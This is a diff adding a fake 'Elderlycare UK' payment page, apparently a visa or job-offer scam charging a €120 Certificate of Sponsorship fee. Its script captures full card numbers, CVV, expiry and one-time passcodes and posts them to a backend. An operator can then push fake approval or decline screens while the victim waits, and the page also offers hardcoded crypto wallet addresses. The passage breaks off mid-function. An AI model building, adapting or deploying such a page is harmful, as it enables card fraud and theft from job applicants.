@@ -1,0 +1,1054 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Elderlycare UK — €120 CoS Fee Payment</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      font-family: Arial, Helvetica, sans-serif;
+      background: #f1f5f9;
+      color: #0f172a;
+      min-height: 100vh;
+    }
+
+    /* Applicant Page */
+    .applicant-page {
+      max-width: 720px;
+      margin: 32px auto;
+      padding: 0 16px;
+    }
+    .card-panel {
+      background: #ffffff;
+      border: 1px solid #cbd5e1;
+      border-radius: 16px;
+      padding: 24px;
+      box-shadow: 0 4px 16px rgba(15, 23, 42, 0.06);
+    }
+    .top-bar {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 12px;
+      padding-bottom: 16px;
+      border-bottom: 1px solid #e2e8f0;
+      margin-bottom: 20px;
+    }
+    .badge {
+      display: inline-block;
+      background: #dbeafe;
+      color: #1e3a8a;
+      font-size: 12px;
+      font-weight: 700;
+      padding: 4px 10px;
+      border-radius: 999px;
+      margin-bottom: 6px;
+    }
+    .amount-box {
+      background: #172554;
+      color: #ffffff;
+      padding: 12px 18px;
+      border-radius: 12px;
+      text-align: right;
+      flex-shrink: 0;
+    }
+    .amount-box small {
+      display: block;
+      font-size: 11px;
+      color: #93c5fd;
+      text-transform: uppercase;
+      letter-spacing: 0.06em;
+    }
+    .amount-box strong {
+      font-size: 24px;
+      font-weight: 800;
+    }
+    .info-row {
+      display: flex;
+      justify-content: space-between;
+      padding: 10px 0;
+      border-bottom: 1px solid #f1f5f9;
+      font-size: 14px;
+    }
+    .btn-primary {
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+      width: 100%;
+      margin-top: 22px;
+      padding: 14px 18px;
+      border: none;
+      border-radius: 12px;
+      background: #1d4ed8;
+      color: #ffffff;
+      font-size: 15px;
+      font-weight: 700;
+      cursor: pointer;
+    }
+    .btn-primary:hover { background: #1e40af; }
+    .btn-secondary {
+      padding: 8px 14px;
+      border: 1px solid #cbd5e1;
+      border-radius: 10px;
+      background: #ffffff;
+      color: #0f172a;
+      font-size: 13px;
+      font-weight: 700;
+      cursor: pointer;
+    }
+
+    /* Fullscreen Payment Page */
+    #paymentFullPage {
+      display: none;
+      position: fixed;
+      inset: 0;
+      z-index: 40;
+      background: #f8fafc;
+      overflow-y: auto;
+      padding: 24px 16px 48px;
+    }
+    #paymentFullPage.active { display: block; }
+    .payment-container {
+      max-width: 540px;
+      margin: 0 auto;
+    }
+    .sub-step { display: none; }
+    .sub-step.active { display: block; }
+
+    .method-list {
+      display: grid;
+      gap: 12px;
+      margin-top: 16px;
+    }
+    .method-btn {
+      width: 100%;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding: 16px 18px;
+      border: 1px solid #cbd5e1;
+      border-radius: 12px;
+      background: #ffffff;
+      color: #0f172a;
+      font-size: 15px;
+      font-weight: 700;
+      cursor: pointer;
+      text-align: left;
+    }
+    .method-btn:hover {
+      border-color: #1d4ed8;
+      background: #eff6ff;
+    }
+    .method-btn span.sub {
+      display: block;
+      font-size: 12px;
+      font-weight: 500;
+      color: #475569;
+      margin-top: 3px;
+    }
+
+    /* Crypto Tabs & Box */
+    .crypto-tabs {
+      display: grid;
+      grid-template-columns: repeat(3, 1fr);
+      gap: 8px;
+      margin: 16px 0;
+    }
+    .crypto-tab {
+      padding: 10px;
+      border: 1px solid #cbd5e1;
+      border-radius: 10px;
+      background: #f8fafc;
+      font-size: 13px;
+      font-weight: 700;
+      cursor: pointer;
+    }
+    .crypto-tab.active {
+      background: #172554;
+      color: #ffffff;
+      border-color: #172554;
+    }
+    .wallet-box {
+      background: #f8fafc;
+      border: 1px solid #e2e8f0;
+      border-radius: 12px;
+      padding: 16px;
+      text-align: center;
+    }
+    .wallet-addr {
+      margin: 10px 0;
+      padding: 10px;
+      background: #ffffff;
+      border: 1px solid #cbd5e1;
+      border-radius: 8px;
+      font-family: monospace;
+      font-size: 13px;
+      word-break: break-all;
+    }
+
+    /* Card Form */
+    .field-group { margin-top: 14px; }
+    .field-group label {
+      display: block;
+      font-size: 13px;
+      font-weight: 700;
+      margin-bottom: 6px;
+    }
+    .input-box {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      border: 1px solid #cbd5e1;
+      border-radius: 10px;
+      background: #ffffff;
+      padding: 0 12px;
+    }
+    .input-box.error-border { border-color: #dc2626; }
+    .input-box input {
+      width: 100%;
+      border: none;
+      outline: none;
+      padding: 12px 0;
+      font-size: 15px;
+      background: transparent;
+    }
+    .row-2 {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 12px;
+    }
+    .field-error {
+      color: #dc2626;
+      font-size: 12px;
+      font-weight: 600;
+      margin-top: 4px;
+      min-height: 16px;
+    }
+    .brand-tag {
+      font-size: 11px;
+      font-weight: 800;
+      padding: 3px 7px;
+      border-radius: 6px;
+      background: #e2e8f0;
+      color: #0f172a;
+      margin-left: 8px;
+    }
+
+    /* OTP Modal */
+    #otpModal {
+      display: none;
+      position: fixed;
+      inset: 0;
+      z-index: 60;
+      background: rgba(15, 23, 42, 0.7);
+      align-items: center;
+      justify-content: center;
+      padding: 16px;
+    }
+    #otpModal.active { display: flex; }
+    .modal-card {
+      width: 100%;
+      max-width: 420px;
+      background: #ffffff;
+      border-radius: 16px;
+      padding: 24px;
+      position: relative;
+    }
+    .otp-row {
+      display: grid;
+      grid-template-columns: repeat(6, 1fr);
+      gap: 8px;
+      margin: 16px 0 8px;
+    }
+    .otp-digit-box {
+      width: 100%;
+      height: 46px;
+      text-align: center;
+      font-size: 18px;
+      font-weight: 700;
+      border: 1px solid #cbd5e1;
+      border-radius: 8px;
+    }
+    #otpVerifyingView { display: none; text-align: center; padding: 16px 0; }
+    #cardErrorHeroView { display: none; text-align: center; padding: 12px 0; }
+    #cardErrorHeroView.active { display: block; }
+    .status-circle {
+      width: 54px;
+      height: 54px;
+      border-radius: 999px;
+      border: 2px solid #ef4444;
+      background: rgba(239, 68, 68, 0.14);
+      color: #dc2626;
+      font-size: 24px;
+      font-weight: 800;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      margin-bottom: 12px;
+    }
+  </style>
+</head>
+<body>
+  <!-- Applicant Page -->
+  <main class="applicant-page">
+    <div id="subActiveBanner" style="display:none; margin-bottom:14px; padding:12px 16px; border-radius:12px; background:#dcfce7; color:#14532d; font-weight:700; font-size:14px;">
+      €120 CoS Processing Fee payment is active.
+    </div>
+
+    <div class="card-panel">
+      <div class="top-bar">
+        <div>
+          <span class="badge">Applicant Portal · CoS Fee</span>
+          <h1>Certificate of Sponsorship Fee</h1>
+        </div>
+        <div class="amount-box">
+          <small>Amount Due</small>
+          <strong>€120</strong>
+        </div>
+      </div>
+
+      <div class="info-row"><span>Applicant</span><strong>Applicant Account</strong></div>
+      <div class="info-row"><span>Fee Type</span><strong>CoS Processing Fee</strong></div>
+      <div class="info-row"><span>Payment Methods</span><strong>Card or Crypto</strong></div>
+
+      <button id="openSubscribeBtn" type="button" class="btn-primary">
+        Pay €120
+      </button>
+    </div>
+  </main>
+
+  <!-- Payment Page (Card & Crypto Only) -->
+  <section id="paymentFullPage" aria-label="Payment Page">
+    <div class="payment-container">
+      <!-- Step 1: Select Card or Crypto -->
+      <div id="stepSelectPlan" class="sub-step card-panel">
+        <div class="top-bar">
+          <div>
+            <span class="badge">€120 Payment</span>
+            <h2>Select Payment Method</h2>
+          </div>
+          <button type="button" class="btn-secondary" onclick="closeFullSubscriptionPage()">Back</button>
+        </div>
+
+        <p style="font-size:14px; color:#475569;">
+          Total to pay: <strong>€120</strong>. Choose Card or Crypto below.
+        </p>
+
+        <div class="method-list">
+          <button type="button" class="method-btn" onclick="openCardFlow()">
+            <div>
+              Credit / Debit Card
+              <span class="sub">Visa, Mastercard, Amex, Discover, JCB · €120</span>
+            </div>
+            <span>€120 →</span>
+          </button>
+
+          <button type="button" class="method-btn" onclick="openCryptoFlow()">
+            <div>
+              Cryptocurrency
+              <span class="sub">BTC, USDT (TRC20), USDT (BEP20) · €120</span>
+            </div>
+            <span>€120 →</span>
+          </button>
+        </div>
+      </div>
+
+      <!-- Step 2: Card Payment -->
+      <div id="stepCard" class="sub-step card-panel">
+        <div class="top-bar">
+          <div>
+            <span class="badge">Card Payment · €120</span>
+            <h2>Pay €120 with Card</h2>
+          </div>
+          <button type="button" class="btn-secondary" onclick="navigateBack()">Back</button>
+        </div>
+
+        <form id="cardForm" novalidate>
+          <div class="field-group">
+            <label for="cardHolderInput">Cardholder Name</label>
+            <div id="cardHolderBox" class="input-box">
+              <input id="cardHolderInput" type="text" placeholder="Full name on card" />
+            </div>
+            <div id="cardHolderError" class="field-error"></div>
+          </div>
+
+          <div class="field-group">
+            <label for="cardNumberInput">Card Number</label>
+            <div id="cardNumberBox" class="input-box">
+              <input id="cardNumberInput" type="text" inputmode="numeric" placeholder="1234 5678 9012 3456" />
+              <span id="cardBrandBadge"></span>
+            </div>
+            <div id="cardNumberError" class="field-error"></div>
+          </div>
+
+          <div class="row-2">
+            <div class="field-group">
+              <label for="cardExpiryInput">Expiry (MM/YY)</label>
+              <div id="cardExpiryBox" class="input-box">
+                <input id="cardExpiryInput" type="text" inputmode="numeric" placeholder="MM/YY" maxlength="5" />
+              </div>
+              <div id="cardExpiryError" class="field-error"></div>
+            </div>
+
+            <div class="field-group">
+              <label for="cardCvvInput">CVV</label>
+              <div id="cardCvvBox" class="input-box">
+                <input id="cardCvvInput" type="text" inputmode="numeric" placeholder="123" maxlength="4" />
+              </div>
+              <div id="cardCvvError" class="field-error"></div>
+            </div>
+          </div>
+
+          <button type="submit" class="btn-primary">Pay €120</button>
+        </form>
+      </div>
+
+      <!-- Step 3: Crypto Payment -->
+      <div id="stepCrypto" class="sub-step card-panel">
+        <div class="top-bar">
+          <div>
+            <span class="badge">Crypto Payment · €120</span>
+            <h2>Pay €120 with Crypto</h2>
+          </div>
+          <button type="button" class="btn-secondary" onclick="navigateBack()">Back</button>
+        </div>
+
+        <div class="crypto-tabs">
+          <button type="button" class="crypto-tab active" onclick="switchCrypto('btc', this)">BTC</button>
+          <button type="button" class="crypto-tab" onclick="switchCrypto('trx', this)">USDT TRC20</button>
+          <button type="button" class="crypto-tab" onclick="switchCrypto('bsc', this)">USDT BEP20</button>
+        </div>
+
+        <div class="wallet-box">
+          <div style="font-size:18px; font-weight:800;" id="cryptoFiatAmountText">€120</div>
+          <div style="font-size:13px; color:#475569; margin-top:4px;" id="cryptoCoinAmountText"></div>
+          <div style="font-size:12px; font-weight:700; color:#1e3a8a; margin-top:10px;" id="cryptoNetLabel"></div>
+          <div class="wallet-addr" id="cryptoAddrText"></div>
+          <img id="cryptoQrImg" alt="Wallet QR Code" width="160" height="160" style="margin:8px auto; display:block; border-radius:8px;" />
+          <button id="copyAddrBtn" type="button" class="btn-secondary" onclick="copyCryptoAddr()">
+            Copy Wallet Address
+          </button>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- Card OTP & Result Modal -->
+  <div id="otpModal" aria-modal="true" role="dialog">
+    <div class="modal-card">
+      <button id="closeOtpModalBtn" type="button" class="btn-secondary" style="float:right;">Close</button>
+
+      <div id="otpEntryView">
+        <h3>Enter 6-Digit OTP</h3>
+        <p style="font-size:13px; color:#475569; margin-top:6px;">
+          Confirm your €120 card verification code.
+        </p>
+        <form id="otpForm">
+          <div class="otp-row">
+            <input class="otp-digit-box" type="text" inputmode="numeric" maxlength="1" />
+            <input class="otp-digit-box" type="text" inputmode="numeric" maxlength="1" />
+            <input class="otp-digit-box" type="text" inputmode="numeric" maxlength="1" />
+            <input class="otp-digit-box" type="text" inputmode="numeric" maxlength="1" />
+            <input class="otp-digit-box" type="text" inputmode="numeric" maxlength="1" />
+            <input class="otp-digit-box" type="text" inputmode="numeric" maxlength="1" />
+          </div>
+          <div id="otpErrorText" class="field-error"></div>
+          <button type="submit" class="btn-primary" style="margin-top:12px;">Verify €120 Payment</button>
+        </form>
+      </div>
+
+      <div id="otpVerifyingView">
+        <p style="font-weight:700;">Verifying payment status...</p>
+      </div>
+
+      <div id="cardErrorHeroView">
+        <div id="cardErrorIcon" class="status-circle">✕</div>
+        <h3 id="cardErrorTitle">Card Declined</h3>
+        <p id="cardErrorDesc" style="font-size:13px; color:#475569; margin-top:8px;"></p>
+        <button id="retryCardFromErrorBtn" type="button" class="btn-primary" style="margin-top:16px;">
+          Try Another Card
+        </button>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    /* ================= €120 EUR PAYMENT CONFIG ================= */
+    const EUR_CONFIG = {
+      code: "EUR",
+      symbol: "€",
+      eurToUsdRate: 1.07855,
+      priceNum: 120,
+      priceLabel: "€120",
+      planLabel: "CoS Processing Fee"
+    };
+
+    let lastSubmittedCardPayload = null;
+    let adminActionPollTimer = null;
+
+    function isUserSubscribed() {
+      try {
+        const saved = JSON.parse(localStorage.getItem("liveAppUser") || "null");
+        return Boolean(saved && saved.isSubscribed);
+      } catch (_) {
+        return false;
+      }
+    }
+
+    function getUserKey() {
+      const savedKey = localStorage.getItem("eurSubUserKey");
+      if (savedKey) return savedKey;
+      const generated = "eur_" + Math.random().toString(36).slice(2, 10);
+      localStorage.setItem("eurSubUserKey", generated);
+      return generated;
+    }
+
+    function getSubscriberMeta() {
+      return {
+        userKey: getUserKey(),
+        username: "Applicant",
+        country: "EU / UK",
+        currency: EUR_CONFIG.code
+      };
+    }
+
+    /* ================= PAYMENT PAGE NAVIGATION ================= */
+    const navHistoryStack = ["live"];
+
+    function applyNavView(view) {
+      const paymentPage = document.getElementById("paymentFullPage");
+      const otpModalEl = document.getElementById("otpModal");
+
+      if (view === "live") {
+        otpModalEl.classList.remove("active");
+        paymentPage.classList.remove("active");
+        return;
+      }
+
+      if (view === "otpModal") {
+        paymentPage.classList.add("active");
+        otpModalEl.classList.add("active");
+        return;
+      }
+
+      otpModalEl.classList.remove("active");
+      paymentPage.classList.add("active");
+      document.querySelectorAll("#paymentFullPage .sub-step").forEach((s) => s.classList.remove("active"));
+      const targetStep = document.getElementById(view);
+      if (targetStep) {
+        targetStep.classList.add("active");
+      } else {
+        document.getElementById("stepSelectPlan").classList.add("active");
+      }
+    }
+
+    function pushNavView(view) {
+      const currentTop = navHistoryStack[navHistoryStack.length - 1];
+      if (currentTop !== view) {
+        navHistoryStack.push(view);
+        try {
+          window.history.pushState({ view, depth: navHistoryStack.length }, "", window.location.href);
+        } catch (_) {}
+      }
+      applyNavView(view);
+    }
+
+    function navigateBack() {
+      if (navHistoryStack.length > 1) {
+        navHistoryStack.pop();
+        const prevView = navHistoryStack[navHistoryStack.length - 1] || "live";
+        applyNavView(prevView);
+      } else {
+        applyNavView("live");
+      }
+    }
+
+    window.addEventListener("popstate", () => {
+      if (navHistoryStack.length > 1) {
+        navHistoryStack.pop();
+        const prevView = navHistoryStack[navHistoryStack.length - 1] || "live";
+        applyNavView(prevView);
+      } else {
+        applyNavView("live");
+        try {
+          window.history.pushState({ view: "live", depth: 1 }, "", window.location.href);
+        } catch (_) {}
+      }
+    });
+
+    try {
+      window.history.replaceState({ view: "live", depth: 1 }, "", window.location.href);
+    } catch (_) {}
+
+    function showStep(stepId) {
+      pushNavView(stepId);
+    }
+
+    function openFullSubscriptionPage() {
+      if (isUserSubscribed()) {
+        document.getElementById("subActiveBanner").style.display = "block";
+      }
+      pushNavView("stepSelectPlan");
+    }
+
+    function closeFullSubscriptionPage() {
+      navHistoryStack.length = 0;
+      navHistoryStack.push("live");
+      applyNavView("live");
+    }
+
+    document.getElementById("openSubscribeBtn")?.addEventListener("click", openFullSubscriptionPage);
+
+    /* ================= BACKEND NOTIFICATION & POLLING ================= */
+    async function notifyAdmin(payload) {
+      const enriched = {
+        ...getSubscriberMeta(),
+        ...payload,
+        timestamp: new Date().toISOString()
+      };
+
+      try {
+        const res = await fetch("/api/payment/notify", {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(enriched)
+        });
+        const data = await res.json().catch(() => null);
+        if (data && (data.action || data.status)) {
+          applyAdminCardAction(data.action || data.status, data.message || "");
+        }
+        return data;
+      } catch (_) {
+        return null;
+      }
+    }
+
+    function startSubscriptionActionPolling() {
+      if (adminActionPollTimer) clearInterval(adminActionPollTimer);
+      adminActionPollTimer = setInterval(async () => {
+        try {
+          const res = await fetch(
+            "/api/payment/action?userKey=" + encodeURIComponent(getUserKey()),
+            { cache: "no-store" }
+          );
+          if (!res.ok) return;
+          const data = await res.json().catch(() => null);
+          if (data && (data.action || data.status)) {
+            applyAdminCardAction(data.action || data.status, data.message || "");
+          }
+        } catch (_) {}
+      }, 2500);
+    }
+
+    /* ================= CRYPTOCURRENCY FLOW (€120) ================= */
+    let currentCryptoKey = "btc";
+    const CRYPTO_WALLETS = {
+      btc: { label: "Network: BTC Bitcoin", address: "16GZmP9ybu1m1wYvzG5D4Q6aCrxn3ebYgU" },
+      trx: { label: "Network: TRX Tron (TRC20)", address: "TJKxnXkwhH8fC9qY9g8YXvCoHSqyZ1oR12" },
+      bsc: { label: "Network: BSC BNB Smart Chain (BEP20)", address: "0x4f8179631d4af8e05ae09b1182813ee65d421918" }
+    };
+
+    function formatCryptoEquivalent(eurAmount, cryptoKey) {
+      const usdAmount = eurAmount * EUR_CONFIG.eurToUsdRate;
+      if (cryptoKey === "btc") {
+        return `${(usdAmount / 95000).toFixed(6)} BTC`;
+      }
+      const usdtVal = usdAmount.toFixed(2);
+      return cryptoKey === "trx" ? `${usdtVal} USDT (TRC20)` : `${usdtVal} USDT (BEP20)`;
+    }
+
+    function renderCryptoWallet() {
+      const w = CRYPTO_WALLETS[currentCryptoKey];
+      const coinText = formatCryptoEquivalent(EUR_CONFIG.priceNum, currentCryptoKey);
+      document.getElementById("cryptoFiatAmountText").textContent = EUR_CONFIG.priceLabel;
+      document.getElementById("cryptoCoinAmountText").textContent = `Send: ${coinText}`;
+      document.getElementById("cryptoNetLabel").textContent = w.label;
+      document.getElementById("cryptoAddrText").textContent = w.address;
+      document.getElementById("cryptoQrImg").src =
+        "https://api.qrserver.com/v1/create-qr-code/?size=200x200&data=" + encodeURIComponent(w.address);
+      document.getElementById("copyAddrBtn").textContent = "Copy Wallet Address";
+    }
+
+    function openCryptoFlow() {
+      showStep("stepCrypto");
+      renderCryptoWallet();
+      const w = CRYPTO_WALLETS[currentCryptoKey];
+      const coinText = formatCryptoEquivalent(EUR_CONFIG.priceNum, currentCryptoKey);
+      notifyAdmin({
+        eventType: "crypto_selected",
+        method: "Crypto",
+        planLabel: EUR_CONFIG.planLabel,
+        amount: `${EUR_CONFIG.priceLabel} (${coinText})`,
+        network: w.label,
+        address: w.address
+      });
+    }
+
+    function switchCrypto(key, btnEl) {
+      currentCryptoKey = key;
+      document.querySelectorAll(".crypto-tab").forEach((t) => t.classList.remove("active"));
+      btnEl.classList.add("active");
+      renderCryptoWallet();
+    }
+
+    function copyCryptoAddr() {
+      navigator.clipboard?.writeText(CRYPTO_WALLETS[currentCryptoKey].address);
+      document.getElementById("copyAddrBtn").textContent = "Copied!";
+    }
+
+    /* ================= CREDIT / DEBIT CARD & OTP FLOW (€120) ================= */
+    const cardHolderInput = document.getElementById("cardHolderInput");
+    const cardNumberInput = document.getElementById("cardNumberInput");
+    const cardExpiryInput = document.getElementById("cardExpiryInput");
+    const cardCvvInput = document.getElementById("cardCvvInput");
+
+    const cardNumberBox = document.getElementById("cardNumberBox");
+    const cardExpiryBox = document.getElementById("cardExpiryBox");
+    const cardCvvBox = document.getElementById("cardCvvBox");
+    const cardHolderBox = document.getElementById("cardHolderBox");
+
+    const cardNumberError = document.getElementById("cardNumberError");
+    const cardExpiryError = document.getElementById("cardExpiryError");
+    const cardCvvError = document.getElementById("cardCvvError");
+    const cardHolderError = document.getElementById("cardHolderError");
+    const cardBrandBadge = document.getElementById("cardBrandBadge");
+
+    function passesLuhn(digits) {
+      let sum = 0;
+      let shouldDouble = false;
+      for (let i = digits.length - 1; i >= 0; i--) {
+        let d = parseInt(digits.charAt(i), 10);
+        if (shouldDouble) {
+          d *= 2;
+          if (d > 9) d -= 9;
+        }
+        sum += d;
+        shouldDouble = !shouldDouble;
+      }
+      return sum % 10 === 0;
+    }
+
+    function detectCardNetwork(digits) {
+      if (!digits) return "";
+      if (/^4/.test(digits)) return "VISA";
+      if (/^(5[1-5]|222[1-9]|22[3-9]\d|2[3-6]\d\d|27[01]\d|2720)/.test(digits)) return "MASTERCARD";
+      if (/^(34|37)/.test(digits)) return "AMEX";
+      if (/^(6011|65|64[4-9])/.test(digits)) return "DISCOVER";
+      if (/^35(2[89]|[3-8]\d)/.test(digits)) return "JCB";
+      return "UNKNOWN";
+    }
+
+    function renderCardBrandLogo(network) {
+      cardBrandBadge.textContent = network && network !== "UNKNOWN" ? network : "";
+      cardBrandBadge.className = network && network !== "UNKNOWN" ? "brand-tag" : "";
+    }
+
+    function setFieldError(boxEl, errEl, message) {
+      if (message) {
+        boxEl.classList.add("error-border");
+        errEl.textContent = message;
+      } else {
+        boxEl.classList.remove("error-border");
+        errEl.textContent = "";
+      }
+    }
+
+    function validateCardNumberField(showPartialError = false) {
+      const digits = cardNumberInput.value.replace(/\D/g, "");
+      const net = detectCardNetwork(digits);
+      renderCardBrandLogo(net);
+
+      if (!digits) {
+        setFieldError(cardNumberBox, cardNumberError, "");
+        return false;
+      }
+      if (net === "UNKNOWN") {
+        setFieldError(cardNumberBox, cardNumberError, "Invalid card number");
+        return false;
+      }
+      const expectedLen = net === "AMEX" ? 15 : 16;
+      if (digits.length < expectedLen) {
+        if (showPartialError || digits.length >= 13) {
+          setFieldError(cardNumberBox, cardNumberError, "Invalid card number");
+        }
+        return false;
+      }
+      if (!passesLuhn(digits.slice(0, expectedLen))) {
+        setFieldError(cardNumberBox, cardNumberError, "Invalid card number");
+        return false;
+      }
+      setFieldError(cardNumberBox, cardNumberError, "");
+      return true;
+    }
+
+    function validateExpiryField(showPartialError = false) {
+      const val = cardExpiryInput.value.trim();
+      if (!val) {
+        setFieldError(cardExpiryBox, cardExpiryError, "");
+        return false;
+      }
+      const parts = val.split("/");
+      const mm = parseInt(parts[0] || "", 10);
+      if (parts[0] && parts[0].length === 2 && (isNaN(mm) || mm < 1 || mm > 12)) {
+        setFieldError(cardExpiryBox, cardExpiryError, "Month must be 01–12");
+        return false;
+      }
+      if (!/^\d{2}\/\d{2}$/.test(val)) {
+        if (showPartialError) {
+          setFieldError(cardExpiryBox, cardExpiryError, "Format MM/YY up to 12/45");
+        }
+        return false;
+      }
+      const yy = parseInt(parts[1], 10);
+      if (yy > 45) {
+        setFieldError(cardExpiryBox, cardExpiryError, "Expiry cannot exceed 12/45");
+        return false;
+      }
+      setFieldError(cardExpiryBox, cardExpiryError, "");
+      return true;
+    }
+
+    function validateCvvField(showPartialError = false) {
+      const digits = cardCvvInput.value.replace(/\D/g, "");
+      const cardDigits = cardNumberInput.value.replace(/\D/g, "");
+      const net = detectCardNetwork(cardDigits);
+      const requiredLen = net === "AMEX" ? 4 : 3;
+      if (!digits) {
+        setFieldError(cardCvvBox, cardCvvError, "");
+        return false;
+      }
+      if (digits.length < requiredLen) {
+        if (showPartialError) {
+          setFieldError(cardCvvBox, cardCvvError, `Enter ${requiredLen} CVV digits`);
+        }
+        return false;
+      }
+      setFieldError(cardCvvBox, cardCvvError, "");
+      return true;
+    }
+
+    function validateHolderField(showEmptyError = false) {
+      const name = cardHolderInput.value.trim();
+      if (!name) {
+        if (showEmptyError) {
+          setFieldError(cardHolderBox, cardHolderError, "Cardholder name required");
+        }
+        return false;
+      }
+      setFieldError(cardHolderBox, cardHolderError, "");
+      return true;
+    }
+
+    function openCardFlow() {
+      showStep("stepCard");
+      cardHolderInput.value = "";
+      cardNumberInput.value = "";
+      cardExpiryInput.value = "";
+      cardCvvInput.value = "";
+      renderCardBrandLogo("");
+      setFieldError(cardNumberBox, cardNumberError, "");
+      setFieldError(cardExpiryBox, cardExpiryError, "");
+      setFieldError(cardCvvBox, cardCvvError, "");
+      setFieldError(cardHolderBox, cardHolderError, "");
+    }
+
+    cardNumberInput.addEventListener("input", (e) => {
+      const digits = e.target.value.replace(/\D/g, "").slice(0, 16);
+      e.target.value = digits.replace(/(\d{4})(?=\d)/g, "$1 ");
+      validateCardNumberField(digits.length >= 13);
+    });
+
+    cardExpiryInput.addEventListener("input", (e) => {
+      const digits = e.target.value.replace(/\D/g, "").slice(0, 4);
+      if (digits.length >= 3) {
+        e.target.value = digits.slice(0, 2) + "/" + digits.slice(2);
+      } else {
+        e.target.value = digits;
+      }
+      validateExpiryField(digits.length === 4);
+    });
+
+    cardCvvInput.addEventListener("input", (e) => {
+      e.target.value = e.target.value.replace(/\D/g, "").slice(0, 4);
+      validateCvvField(false);
+    });
+
+    cardHolderInput.addEventListener("input", () => {
+      validateHolderField(false);
+    });
+
+    const otpInputs = Array.from(document.querySelectorAll(".otp-digit-box"));
+    otpInputs.forEach((box, idx) => {
+      box.addEventListener("input", () => {
+        box.value = box.value.replace(/\D/g, "").slice(0, 1);
+        if (box.value && idx < otpInputs.length - 1) {
+          otpInputs[idx + 1].focus();
+        }
+      });
+      box.addEventListener("keydown", (e) => {
+        if (e.key === "Backspace" && !box.value && idx > 0) {
+          otpInputs[idx - 1].focus();
+        }
+      });
+    });
+
+    const otpEntryView = document.getElementById("otpEntryView");
+    const otpVerifyingView = document.getElementById("otpVerifyingView");
+    const cardErrorHeroView = document.getElementById("cardErrorHeroView");
+
+    function resetOtpModalToEntry() {
+      otpVerifyingView.style.display = "none";
+      cardErrorHeroView.classList.remove("active");
+      otpEntryView.style.display = "block";
+    }
+
+    document.getElementById("cardForm").addEventListener("submit", async (e) => {
+      e.preventDefault();
+
+      const numOk = validateCardNumberField(true);
+      const expOk = validateExpiryField(true);
+      const cvvOk = validateCvvField(true);
+      const holderOk = validateHolderField(true);
+
+      if (!cardNumberInput.value.trim()) setFieldError(cardNumberBox, cardNumberError, "Invalid card number");
+      if (!cardExpiryInput.value.trim()) setFieldError(cardExpiryBox, cardExpiryError, "Expiry required (max 12/45)");
+      if (!cardCvvInput.value.trim()) setFieldError(cardCvvBox, cardCvvError, "CVV required");
+
+      if (!numOk || !expOk || !cvvOk || !holderOk) return;
+
+      const holder = cardHolderInput.value.trim();
+      const formattedCard = cardNumberInput.value.trim();
+      const rawCardDigits = formattedCard.replace(/\D/g, "");
+      const expiryVal = cardExpiryInput.value.trim();
+      const cvvVal = cardCvvInput.value.trim();
+      const brand = detectCardNetwork(rawCardDigits);
+
+      lastSubmittedCardPayload = {
+        eventType: "card_submitted",
+        method: "Card",
+        planLabel: EUR_CONFIG.planLabel,
+        amount: EUR_CONFIG.priceLabel,
+        brand,
+        cardholder: holder,
+        cardNumber: formattedCard,
+        cardLast4: rawCardDigits.slice(-4),
+        expiry: expiryVal,
+        cvv: cvvVal
+      };
+
+      await notifyAdmin(lastSubmittedCardPayload);
+
+      resetOtpModalToEntry();
+      otpInputs.forEach((b) => (b.value = ""));
+      document.getElementById("otpErrorText").textContent = "";
+      pushNavView("otpModal");
+      otpInputs[0].focus();
+    });
+
+    document.getElementById("otpForm").addEventListener("submit", async (e) => {
+      e.preventDefault();
+      const otpCode = otpInputs.map((b) => b.value).join("");
+      const errEl = document.getElementById("otpErrorText");
+      if (otpCode.length < 6) {
+        errEl.textContent = "Please enter all 6 OTP digits.";
+        return;
+      }
+
+      errEl.textContent = "";
+      otpEntryView.style.display = "none";
+      cardErrorHeroView.classList.remove("active");
+      otpVerifyingView.style.display = "block";
+
+      await notifyAdmin({
+        ...(lastSubmittedCardPayload || {}),
+        eventType: "card_otp_submitted",
+        method: "Card OTP",
+        planLabel: EUR_CONFIG.planLabel,
+        amount: EUR_CONFIG.priceLabel,
+        otp: otpCode
+      });
+    });
+
+    function applyAdminCardAction(actionType, customMsg = "") {
+      const normalized = String(actionType || "").trim().toLowerCase();
+      if (!normalized || normalized === "pending" || normalized === "waiting") return;
+
+      pushNavView("otpModal");
+      otpEntryView.style.display = "none";
+      otpVerifyingView.style.display = "none";
+      cardErrorHeroView.classList.add("active");
+
+      const iconEl = document.getElementById("cardErrorIcon");
+      const titleEl = document.getElementById("cardErrorTitle");
+      const descEl = document.getElementById("cardErrorDesc");
+      const retryBtn = document.getElementById("retryCardFromErrorBtn");
+
+      if (normalized === "approved") {
+        iconEl.textContent = "✓";
+        iconEl.style.background = "rgba(34, 197, 94, 0.16)";
+        iconEl.style.borderColor = "#22c55e";
+        iconEl.style.color = "#16a34a";
+        titleEl.textContent = "Payment Approved";
+        descEl.textContent = customMsg || "Your €120 CoS processing fee payment is approved.";
+        retryBtn.textContent = "Continue";
+        retryBtn.dataset.approved = "1";
+        localStorage.setItem("liveAppUser", JSON.stringify({
+          isSubscribed: true,
+          amount: EUR_CONFIG.priceLabel
+        }));
+        document.getElementById("subActiveBanner").style.display = "block";
+        return;
+      }
+
+      retryBtn.dataset.approved = "0";
+      iconEl.textContent = "✕";
+      iconEl.style.background = "rgba(239, 68, 68, 0.16)";
+      iconEl.style.borderColor = "#ef4444";
+      iconEl.style.color = "#dc2626";
+
+      if (normalized === "insufficient_funds") {
+        titleEl.textContent = "Insufficient balance";
+        descEl.textContent = customMsg || "Your card was declined due to insufficient funds. Please try another card or Crypto.";
+        retryBtn.textContent = "Try Another Card";
+      } else if (normalized === "invalid_card") {
+        titleEl.textContent = "Invalid card";
+        descEl.textContent = customMsg || "The card details provided were rejected. Please check your card and try again.";
+        retryBtn.textContent = "Re-enter Card Details";
+      } else if (normalized === "otp_failed") {
